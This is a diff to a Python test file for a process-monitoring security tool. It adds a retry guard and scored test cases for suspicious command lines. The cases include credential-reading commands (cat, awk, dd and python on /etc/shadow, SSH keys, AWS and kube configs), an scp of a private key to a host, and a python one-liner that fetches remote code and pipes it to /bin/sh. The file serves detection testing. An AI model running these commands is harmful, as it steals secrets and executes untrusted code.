@@ -32,8 +32,11 @@ from aegisx_api.protect.rules_extra import extra_findings
 def live_facts(proc: subprocess.Popen[bytes], *argv: str) -> dict[str, object]:
     """The kernel reports an exec once it is complete; Popen may return a moment earlier."""
     for _ in range(200):
-        if Path(f"/proc/{proc.pid}/environ").read_bytes():
-            break
+        try:
+            if Path(f"/proc/{proc.pid}/environ").read_bytes():
+                break
+        except ProcessLookupError:  # exactly between the old program and the new one
+            pass
         time.sleep(0.01)
     return capture_facts(proc.pid, os.getpid(), argv)
 
@@ -255,6 +258,16 @@ def test_a_decoded_pipeline_is_part_of_the_story(
     (["cat", "/home/u/.ssh/id_rsa"], 65),
     (["cat", "/home/u/.netrc", "/home/u/.aws/credentials"], 65),
     (["cat", "/home/u/.kube/config"], 45),
+    (["awk", "NR==1{print}", "/etc/shadow"], 65),
+    (["dd", "if=/etc/shadow"], 65),
+    (["python3", "-c", "print(open('/etc/shadow').read())"], 65),
+    (["ls", "-la", "/etc/shadow", "/etc/sudoers"], 0),
+    (["python3", "-c", "import urllib.request, subprocess; c = urllib.request.urlopen('http://h/p')"
+                       ".read(); subprocess.run(['/bin/sh'], input=c)"], 80),
+    (["python3", "-c", "import urllib.request; print(urllib.request.urlopen('http://h/').read())"],
+     0),
+    (["crontab", "-"], 45),
+    (["crontab", "-l"], 0),
     (["cat", "/tmp/x-itv/.ssh/id_ed25519"], 65),  # "-i" inside a folder name hides nothing
     (["scp", "/tmp/x-itv/.ssh/id_ed25519", "h:"], 85),
     (["grep", "-i", "/home/u/.netrc", "/home/u/.ssh/id_rsa"], 0),  # grep is not a reader here
